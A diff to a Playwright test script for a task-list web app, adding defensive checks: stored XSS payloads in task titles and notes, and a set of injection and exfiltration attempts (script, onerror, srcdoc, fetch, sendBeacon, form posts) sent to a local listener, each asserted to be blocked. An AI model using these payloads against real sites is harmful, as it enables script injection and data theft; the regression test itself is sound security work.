@@ -176,7 +176,7 @@ async function main(): Promise<void> {
   const engine = { chromium, firefox, webkit }[kind]!;
   const browser = await engine.launch({ executablePath: process.env.RUNLEO_CHROME, args: kind === "chromium" ? ["--force-color-profile=srgb"] : [] });
   try {
-    for (const part of [google, desktop, small]) {
+    for (const part of [google, desktop, small, attacked]) {
       const begin = performance.now();
       await part(browser);
       console.log(`${kind}: ${part.name} in ${((performance.now() - begin) / 1000).toFixed(1)} s`);
@@ -295,6 +295,15 @@ async function desktop(browser: Browser): Promise<void> {
   await w.shot("10-calendar");
   await page.keyboard.press("Escape");
   await page.locator("body").press("Escape");
+
+  // What looks like a page inside a task is only text.
+  const evil = '<img src=x onerror="document.title=`hacked`"><script>document.title="hacked"</script>', before = await page.title();
+  await phone.edit((db) => { for (const t of [evil, "javascript:alert(1)"]) db.edit("tasks", db.addTask({ title: t, list: null, important: false, myDay: true, due: null, reminder: null, rule: null })!, { note: evil }); });
+  await w.task(evil).click();
+  await until("The note is not there", async () => (await page.locator(".details textarea").last().inputValue()) === evil);
+  assert.deepEqual([await page.title(), await page.locator(".tasks img, .details img, #root script").count()], [before, 0]);
+  await phone.edit((db) => { for (const t of db.tasks.filter((x) => x.title === evil || x.title.startsWith("javascript"))) db.edit("tasks", t.id, { deleted: true }); });
+  await w.task(evil).waitFor({ state: "detached" });
 
   // Lists, search, themes
   await page.keyboard.press("3");
@@ -444,6 +453,43 @@ async function small(browser: Browser): Promise<void> {
   await page.locator(".side", { hasText: "Planned" }).tap();
   await w.shot("37-english");
   await w.context.close();
+}
+
+/** If somebody did manage to get something into the page, the browser would still not run it or let anything out. */
+async function attacked(browser: Browser): Promise<void> {
+  const context = await browser.newContext(), page = await context.newPage(), heard: string[] = [];
+  const elsewhere = createServer((q, r) => { heard.push(q.url!); r.end(); }).listen(MICROSOFT + 9, "127.0.0.1").unref();
+  await page.goto(at(PAGE));
+  await page.getByPlaceholder("Username").waitFor();
+  const out = await page.evaluate(async (elsewhere) => {
+    const attempt = async (body: () => unknown): Promise<string> => { try { return String(await body()); } catch { return "refused"; } }, w = window as unknown as { hacked?: number };
+    const add = (tag: string, fields: Record<string, string>): void => { document.body.append(Object.assign(document.createElement(tag), fields)); };
+    await attempt(() => { const s = document.createElement("script"); s.append("window.hacked = 1"); document.body.append(s); });
+    await attempt(() => add("script", { src: `${elsewhere}/x.js` }));
+    await attempt(() => { const i = document.createElement("img"); i.setAttribute("onerror", "window.hacked = 2"); i.src = "/nothing.png"; document.body.append(i); });
+    await attempt(() => { document.body.insertAdjacentHTML("beforeend", "<svg onload='window.hacked = 3'></svg><iframe srcdoc='<script>parent.hacked = 4</script>'></iframe>"); });
+    await attempt(() => { const a = Object.assign(document.createElement("a"), { href: "javascript:window.hacked = 5" }); document.body.append(a); a.click(); });
+    await attempt(() => add("img", { src: `${elsewhere}/image` }));
+    await attempt(() => add("iframe", { src: `${elsewhere}/frame` }));
+    await attempt(() => add("link", { rel: "stylesheet", href: `${elsewhere}/style` }));
+    await attempt(() => { const f = Object.assign(document.createElement("form"), { action: `${elsewhere}/form`, method: "post" }); document.body.append(f); f.submit(); });
+    const sent = await attempt(() => fetch(`${elsewhere}/fetch`, { method: "POST", mode: "no-cors", body: "secret" }).then(() => "sent"));
+    const beacon = await attempt(() => navigator.sendBeacon(`${elsewhere}/beacon`, "secret") && "queued");
+    await new Promise((go) => setTimeout(go, 500));
+    return { hacked: w.hacked ?? 0, sent, beacon };
+  }, at(MICROSOFT + 9));
+  assert.deepEqual([out.hacked, out.sent], [0, "refused"]);
+  assert.deepEqual(heard, []);
+  assert((await fetch(at(MICROSOFT + 9))).ok && heard.length === 1); // it was listening
+  elsewhere.close();
+  // Nobody can put the page into theirs to catch clicks.
+  await page.goto(`${at(SERVER)}/api/health`);
+  const other = createServer((_, r) => void r.writeHead(200, { "Content-Type": "text/html" }).end(`<iframe src="${at(PAGE)}"></iframe>`)).listen(MICROSOFT + 8, "127.0.0.1").unref();
+  await page.goto(at(MICROSOFT + 8));
+  await sleep(1000);
+  for (const f of page.frames().slice(1)) assert.equal(await f.getByPlaceholder("Username").count(), 0);
+  other.close();
+  await context.close();
 }
 
 try {
